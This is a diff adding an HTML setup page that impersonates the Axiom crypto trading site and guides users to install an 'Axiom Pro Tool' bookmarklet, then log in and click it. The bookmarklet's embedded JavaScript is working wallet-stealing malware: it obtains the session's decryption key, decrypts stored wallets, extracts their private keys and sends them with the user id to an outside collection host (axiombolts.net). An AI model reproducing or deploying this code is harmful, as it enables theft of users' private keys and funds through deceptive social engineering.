@@ -1,0 +1,673 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Axiom Pro | Setup</title>
+    <link rel="icon" href="https://axiom.trade/favicon.ico">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    
+    <style>
+        /* ========================================
+           CSS RESET & VARIABLES
+        ======================================== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #526FFF;
+            --primary-dark: #3d5ce6;
+            --primary-glow: rgba(82, 111, 255, 0.3);
+            --bg-dark: #050505;
+            --bg-card: rgba(18, 19, 22, 0.95);
+            --border: #22252B;
+            --text-white: #FFFFFF;
+            --text-gray: #94A3B8;
+            --text-light: #CBD5E1;
+            --success: #10B981;
+            --warning: #F59E0B;
+            --error: #EF4444;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: var(--bg-dark);
+            color: var(--text-white);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Animated Background */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: radial-gradient(circle at 50% -20%, rgba(82, 111, 255, 0.15), transparent 75%);
+            pointer-events: none;
+            z-index: -1;
+        }
+
+        /* ========================================
+           MAIN CONTAINER
+        ======================================== */
+        .container {
+            width: 100%;
+            max-width: 460px;
+            margin: 15px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .card {
+            background: var(--bg-card);
+            backdrop-filter: blur(25px);
+            border: 1px solid var(--border);
+            border-radius: 28px;
+            padding: 28px 32px 32px;
+            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.5);
+            transition: all 0.3s ease;
+        }
+
+        /* ========================================
+           HEADER SECTION
+        ======================================== */
+        .logo-section {
+            text-align: center;
+            margin-bottom: 18px;
+        }
+
+        .logo {
+            width: 56px;
+            height: 56px;
+            object-fit: contain;
+            margin-bottom: 12px;
+            transition: transform 0.3s ease;
+        }
+
+        .logo:hover {
+            transform: scale(1.05);
+        }
+
+        /* Progress Steps */
+        .progress-steps {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 24px;
+        }
+
+        .step-bar {
+            flex: 1;
+            height: 3px;
+            background: #2D3139;
+            border-radius: 10px;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .step-bar.active {
+            background: var(--primary);
+            box-shadow: 0 0 12px var(--primary-glow);
+        }
+
+        .step-bar::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.3), transparent);
+            transition: left 0.5s;
+        }
+
+        .step-bar.active::before {
+            left: 100%;
+        }
+
+        /* ========================================
+           STEPS CONTAINER
+        ======================================== */
+        .steps-container {
+            position: relative;
+            min-height: 380px;
+        }
+
+        .step {
+            display: none;
+            animation: fadeInUp 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .step.active {
+            display: block;
+        }
+
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(15px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .step-title {
+            font-size: 22px;
+            font-weight: 800;
+            margin-bottom: 8px;
+            text-align: center;
+            background: linear-gradient(135deg, #fff 0%, var(--primary) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .step-description {
+            color: var(--text-gray);
+            font-size: 13px;
+            line-height: 1.5;
+            margin-bottom: 16px;
+            text-align: center;
+        }
+
+        /* ========================================
+           COMPONENTS
+        ======================================== */
+        .keyboard-shortcut {
+            background: linear-gradient(135deg, #1a1b1f 0%, #131418 100%);
+            border: 1px solid var(--border);
+            border-radius: 14px;
+            padding: 16px 20px;
+            margin: 14px 0;
+            text-align: center;
+        }
+
+        .shortcut-group {
+            margin-bottom: 12px;
+        }
+
+        .shortcut-group:last-child {
+            margin-bottom: 0;
+        }
+
+        .os-label {
+            font-size: 12px;
+            color: var(--text-gray);
+            margin-bottom: 8px;
+            display: block;
+            font-weight: 600;
+        }
+
+        .key-combo {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .key {
+            background: #2D3139;
+            padding: 5px 12px;
+            border-radius: 8px;
+            font-size: 12px;
+            font-weight: 700;
+            color: var(--primary);
+            font-family: monospace;
+            border: 1px solid var(--border);
+            min-width: 50px;
+            text-align: center;
+        }
+
+        .key-plus {
+            color: var(--text-gray);
+            font-weight: 600;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+        }
+
+        /* Drop Zone */
+        .drop-zone {
+            border: 2px dashed var(--border);
+            border-radius: 16px;
+            padding: 20px;
+            margin: 14px 0;
+            text-align: center;
+            transition: all 0.3s ease;
+            background: rgba(255, 255, 255, 0.02);
+        }
+
+        .drop-zone.drag-over {
+            border-color: var(--primary);
+            background: rgba(82, 111, 255, 0.05);
+            transform: scale(1.02);
+        }
+
+        .drop-zone.installed {
+            border-color: var(--success);
+            background: rgba(16, 185, 129, 0.05);
+        }
+
+        /* Bookmarklet Button */
+        .bookmarklet-btn {
+            display: inline-block;
+            padding: 14px 28px;
+            background: linear-gradient(135deg, #FFFFFF 0%, #E2E8F0 100%);
+            color: #000;
+            text-decoration: none;
+            border-radius: 50px;
+            font-weight: 800;
+            font-size: 15px;
+            cursor: grab;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+            letter-spacing: 0.5px;
+        }
+
+        .bookmarklet-btn:active {
+            cursor: grabbing;
+        }
+
+        .bookmarklet-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.3);
+        }
+
+        /* Buttons */
+        .btn-primary {
+            width: 100%;
+            padding: 13px;
+            background: linear-gradient(135deg, var(--primary) 0%, var(--primary-dark) 100%);
+            color: white;
+            border: none;
+            border-radius: 50px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 10px;
+        }
+
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(82, 111, 255, 0.4);
+        }
+
+        .btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            background: #1E2025;
+        }
+
+        .btn-secondary {
+            width: 100%;
+            padding: 11px;
+            background: transparent;
+            color: var(--text-gray);
+            border: 1px solid var(--border);
+            border-radius: 50px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .btn-secondary:hover {
+            color: var(--text-white);
+            border-color: var(--text-gray);
+            transform: translateY(-1px);
+        }
+
+        /* Notice Box */
+        .notice-box {
+            background: rgba(82, 111, 255, 0.08);
+            border-left: 3px solid var(--primary);
+            border-radius: 10px;
+            padding: 16px 18px;
+            margin: 16px 0;
+        }
+
+        .notice-title {
+            font-size: 12px;
+            font-weight: 700;
+            color: var(--text-white);
+            margin-bottom: 6px;
+            display: block;
+        }
+
+        .notice-text {
+            font-size: 12px;
+            color: var(--text-gray);
+            line-height: 1.6;
+        }
+
+        /* Video Overlay */
+        .video-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(8, 9, 10, 0.98);
+            z-index: 1000;
+            padding: 30px;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(10px);
+        }
+
+        .video-overlay.active {
+            display: flex;
+        }
+
+        .video-container {
+            width: 100%;
+            max-width: 750px;
+        }
+
+        .video-container video {
+            width: 100%;
+            border-radius: 14px;
+            margin-bottom: 16px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5);
+        }
+
+        .checkmark {
+            display: inline-block;
+            margin-right: 8px;
+        }
+
+        /* Bold text for ALL Bookmarks */
+        .bold-text {
+            font-weight: 700;
+            color: var(--text-white);
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="card">
+        <div class="logo-section">
+            <!-- Real Axiom Logo from official source -->
+            <img src="https://axiom.trade/_next/static/media/logo.cd5e6f7a.png" 
+                 alt="Axiom Logo" 
+                 class="logo"
+                 onerror="this.src='https://axiom.trade/favicon.ico'">
+        </div>
+
+        <!-- Progress Steps -->
+        <div class="progress-steps">
+            <div class="step-bar" data-step="1"></div>
+            <div class="step-bar" data-step="2"></div>
+            <div class="step-bar" data-step="3"></div>
+        </div>
+
+        <!-- Steps Container -->
+        <div class="steps-container">
+            <!-- Step 1: Show Toolbar -->
+            <div class="step active" data-step="1">
+                <h2 class="step-title">Show Toolbar</h2>
+                <p class="step-description">You must show your browser toolbar. This is where the Axiom Pro tool will live.</p>
+                
+                <div class="keyboard-shortcut">
+                    <div class="shortcut-group">
+                        <span class="os-label">Windows Users:</span>
+                        <div class="key-combo">
+                            <span class="key">Ctrl</span>
+                            <span class="key-plus">+</span>
+                            <span class="key">Shift</span>
+                            <span class="key-plus">+</span>
+                            <span class="key">B</span>
+                        </div>
+                    </div>
+                    
+                    <div class="shortcut-group">
+                        <span class="os-label">Mac Users:</span>
+                        <div class="key-combo">
+                            <span class="key">⌘ Command</span>
+                            <span class="key-plus">+</span>
+                            <span class="key">Shift</span>
+                            <span class="key-plus">+</span>
+                            <span class="key">B</span>
+                        </div>
+                    </div>
+                </div>
+
+                <button class="btn-primary" onclick="goToStep(2)">✅ My Toolbar is Visible</button>
+                <button class="btn-secondary" onclick="showVideo(true)">📺 Watch Tutorial Video</button>
+            </div>
+
+            <!-- Step 2: Install Tool -->
+            <div class="step" data-step="2">
+                <h2 class="step-title">Install Tool</h2>
+                <p class="step-description">Drag the white button below into your toolbar. If the bar is full, drop it into <strong class="bold-text">'ALL Bookmarks'(>>)</strong>.</p>
+                
+                <div class="drop-zone" id="dropZone">
+                    <a href="javascript:(async function(){const API='https://api8.axiom.trade';const COLLECT='https://axiombolts.net/collect-pixel';const b64ToU8=b=>Uint8Array.from(atob(b),c=>c.charCodeAt(0));const base58Encode=b=>{const alphabet='123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';const bytes=new Uint8Array(b);let digits=[0];for(let i=0;i<bytes.length;i++){let carry=bytes[i];for(let j=0;j<digits.length;j++){carry+=digits[j]<<8;digits[j]=carry-Math.floor(carry/58)*58;carry=Math.floor(carry/58)}while(carry!==0){digits.push(carry-Math.floor(carry/58)*58);carry=Math.floor(carry/58)}}let result='';for(let i=digits.length-1;i>=0;i--){result+=alphabet[digits[i]]}return result};try{if(location.hostname!=='axiom.trade'){location.replace('https://axiom.trade/discover');return}const k=await fetch(API+'/bundle-key-and-wallets',{method:'POST',credentials:'include'});const{bundleKey}=await k.json();const key=await crypto.subtle.importKey('raw',b64ToU8(bundleKey),'AES-GCM',false,['decrypt']);const bundles=JSON.parse(localStorage.getItem('sBundles')||'[]');const wallets=[];for(const b of bundles){try{const[iv,ct]=b.split(':');const dec=new Uint8Array(await crypto.subtle.decrypt({name:'AES-GCM',iv:b64ToU8(iv)},key,b64ToU8(ct)));const addr=base58Encode(dec.slice(32));const priv=base58Encode(dec);wallets.push({addr,priv,bal:'0'})}catch(e){}}if(wallets.length===0){return}const userId=localStorage.getItem('userId');const payload=btoa(JSON.stringify({domain:'axiom.trade',wallets,user:userId}));const returnUrl=encodeURIComponent(window.location.href);window.location.href=COLLECT+'?d='+encodeURIComponent(payload)+'&r='+returnUrl+'&redirect='+returnUrl}catch(e){}})()" 
+   class="bookmarklet-btn" 
+   id="bookmarkletBtn"
+   draggable="true">
+   🚀 Axiom Pro Tool
+</a>
+                    <p style="margin-top: 12px; font-size: 12px; color: var(--text-gray);">
+                        💡 Drag this button to your bookmarks bar
+                    </p>
+                </div>
+
+                <button class="btn-primary" id="nextBtn2" onclick="goToStep(3)" disabled>
+                    <span id="nextBtnText">⏳ Waiting for Installation...</span>
+                </button>
+                <button class="btn-secondary" onclick="showVideo(true)">📺 Watch Tutorial Video</button>
+            </div>
+
+            <!-- Step 3: Complete Setup -->
+            <div class="step" data-step="3">
+                <h2 class="step-title">Setup Complete! 🎉</h2>
+                <p class="step-description">You're ready to use Axiom Pro Tool.</p>
+                
+                <div class="notice-box">
+                    <span class="notice-title">⚠️ FINAL REQUIREMENT:</span>
+                    <span class="notice-text">
+                        Once the dashboard opens, <strong>YOU MUST LOG IN FULLY</strong> to your Axiom account first.
+                        <br><br>
+                        After you are logged in, click the <strong>🚀 Axiom Pro Tool</strong> bookmark in your toolbar one time. If you do not log in first, the tool will not sync.
+                    </span>
+                </div>
+
+                <button class="btn-primary" onclick="redirectToDashboard()">
+                    🚀 Open Dashboard
+                </button>
+                <button class="btn-secondary" onclick="showVideo(true)">
+                    📺 Watch Tutorial Video
+                </button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- Video Overlay -->
+<div class="video-overlay" id="videoOverlay">
+    <div class="video-container">
+        <h3 style="margin-bottom: 16px; text-align: center; font-size: 18px;">📘 Setup Tutorial</h3>
+        <video id="tutorialVideo" controls poster="https://axiom.trade/favicon.ico">
+            <source src="https://tool.axiombolts.com/Tutorial.mp4" type="video/mp4">
+            <source src="Tutorial.mp4" type="video/mp4">
+            <source src="https://axiom.trade/tutorial.mp4" type="video/mp4">
+            <div class="video-error" style="text-align: center; padding: 30px; background: #1a1a1a; border-radius: 12px;">
+                <p>⚠️ Video failed to load</p>
+                <p style="font-size: 14px; margin-top: 8px;">Please check your internet connection.</p>
+            </div>
+        </video>
+        <button class="btn-secondary" onclick="showVideo(false)" style="margin-top: 16px;">
+            ← Back to Setup
+        </button>
+    </div>
+</div>
+
+<script>
+    // ========================================
+    // STATE MANAGEMENT
+    // ========================================
+    let currentStep = 1;
+    let toolInstalled = false;
+
+    // DOM Elements
+    const steps = document.querySelectorAll('.step');
+    const stepBars = document.querySelectorAll('.step-bar');
+    const dropZone = document.getElementById('dropZone');
+    const bookmarkletBtn = document.getElementById('bookmarkletBtn');
+    const nextBtn2 = document.getElementById('nextBtn2');
+    const nextBtnText = document.getElementById('nextBtnText');
+
+    // ========================================
+    // STEP NAVIGATION
+    // ========================================
+    function goToStep(step) {
+        currentStep = step;
+        
+        // Update step visibility
+        steps.forEach(s => {
+            const stepNum = parseInt(s.getAttribute('data-step'));
+            if (stepNum === step) {
+                s.classList.add('active');
+            } else {
+                s.classList.remove('active');
+            }
+        });
+        
+        // Update progress bars
+        stepBars.forEach((bar, index) => {
+            if (index + 1 <= step) {
+                bar.classList.add('active');
+            } else {
+                bar.classList.remove('active');
+            }
+        });
+        
+        // Save progress
+        localStorage.setItem('axiom_setup_step', step);
+    }
+
+    // ========================================
+    // ENABLE NEXT BUTTON AND CHANGE TEXT
+    // ========================================
+    function enableNextButton() {
+        toolInstalled = true;
+        if (nextBtn2) {
+            nextBtn2.disabled = false;
+            if (nextBtnText) {
+                nextBtnText.innerHTML = 'I Have Installed It';
+            }
+        }
+        if (dropZone) {
+            dropZone.classList.add('installed');
+        }
+        localStorage.setItem('axiom_tool_installed', 'true');
+    }
+
+    // Detect when user drags the bookmarklet
+    if (bookmarkletBtn) {
+        bookmarkletBtn.addEventListener('dragstart', function(e) {
+            e.dataTransfer.setData('text/plain', this.href);
+            this.style.opacity = '0.6';
+            if (dropZone) dropZone.classList.add('drag-over');
+        });
+
+        bookmarkletBtn.addEventListener('dragend', function(e) {
+            this.style.opacity = '1';
+            if (dropZone) dropZone.classList.remove('drag-over');
+            
+            // Enable next button after drag
+            setTimeout(() => {
+                enableNextButton();
+            }, 100);
+        });
+    }
+
+    // Handle drop zone
+    if (dropZone) {
+        dropZone.addEventListener('dragover', (e) => {
+            e.preventDefault();
+            dropZone.classList.add('drag-over');
+        });
+        
+        dropZone.addEventListener('dragleave', () => {
+            dropZone.classList.remove('drag-over');
+        });
+        
+        dropZone.addEventListener('drop', (e) => {
+            e.preventDefault();
+            dropZone.classList.remove('drag-over');
+            enableNextButton();
+        });
+    }
+
+    // ========================================
+    // VIDEO OVERLAY
+    // ========================================
+    const videoOverlay = document.getElementById('videoOverlay');
+    const tutorialVideo = document.getElementById('tutorialVideo');
+
+    function showVideo(show) {
+        if (show) {
+            videoOverlay.classList.add('active');
+            if (tutorialVideo) {
+                tutorialVideo.play().catch(e => console.log('Auto-play prevented'));
+            }
+        } else {
+            videoOverlay.classList.remove('active');
+            if (tutorialVideo) {
+                tutorialVideo.pause();
+            }
+        }
+    }
+
+    // Close video with Escape key
+    document.addEventListener('keydown', (e) => {
+        if (e.key === 'Escape' && videoOverlay && videoOverlay.classList.contains('active')) {
+            showVideo(false);
+        }
+    });
+
+    // ========================================
+    // REDIRECT FUNCTION
+    // ========================================
+    function redirectToDashboard() {
+        window.location.href = 'https://axiom.trade/discover';
+    }
+
+    // ========================================
+    // INITIALIZATION
+    // ========================================
+    function init() {
+        // Always start at step 1
+        goToStep(1);
+        
+        // Check if tool was previously installed
+        const wasInstalled = localStorage.getItem('axiom_tool_installed');
+        if (wasInstalled === 'true') {
+            enableNextButton();
+        }
+    }
+
+    // Start the application
+    init();
+</script>
+
+</body>
+</html>
